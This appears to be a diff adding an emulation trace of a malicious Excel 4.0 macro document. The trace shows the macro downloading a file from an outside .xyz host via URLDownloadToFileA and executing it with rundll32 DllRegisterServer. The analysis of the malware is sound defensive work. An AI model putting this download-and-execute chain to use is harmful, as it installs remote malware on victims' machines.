@@ -1,0 +1,16 @@
+DOC:document                                     , Load              , opened Excel 97-2003 workbook (.xls); container: CFB compound file
+DOC:document                                     , Load              , XLM workbook loaded; entry point: Doc3!AU11
+DOC:document                                     , EmulationFlow     , XLM flow: exact; entrypoint: Doc3!AU11
+XLM:AU13                                         , FullEvaluation    , FORMULA("URLMon",Doc1!A110)
+WINRT                                            , CallDLL           , 0.URLMon("JJCCBB",0,"http://wyhfi19vkwt03hcrle.xyz/apple.gif","..\askgdrgh.yju",0,0) -> 0 [PartialEvaluation]
+XLM:AU14                                         , FullEvaluation    , FORMULA("URLDownloadToFileA",Doc1!A111)
+XLM:AU15                                         , FullEvaluation    , FORMULA("JJCCBB",Doc1!A112)
+XLM:AU16                                         , FullEvaluation    , FORMULA("http://wyhfi19vkwt03hcrle.xyz/apple.gif",Doc1!A113)
+XLM:AU17                                         , FullEvaluation    , FORMULA("rundll3",Doc1!A115)
+XLM:AU18                                         , FullEvaluation    , FORMULA(",DllRegisterServer",Doc1!A116)
+XLM:AU22                                         , HostAction        , CALL(0,"URLMon","URLDownloadToFileA","JJCCBB",0,"http://wyhfi19vkwt03hcrle.xyz/apple.gif","..\askgdrgh.yju",0,0)
+XLM:AU24                                         , FullEvaluation    , Doc1!AJ5()
+XLM:AJ5                                          , HostAction        , EXEC("rundll32 ..\askgdrgh.yju,DllRegisterServer")
+XLM:AJ5                                          , FullEvaluation    , Doc2!A100()
+XLM:AJ5                                          , FullEvaluation    , true
+XLM:A100                                         , End               , HALT()
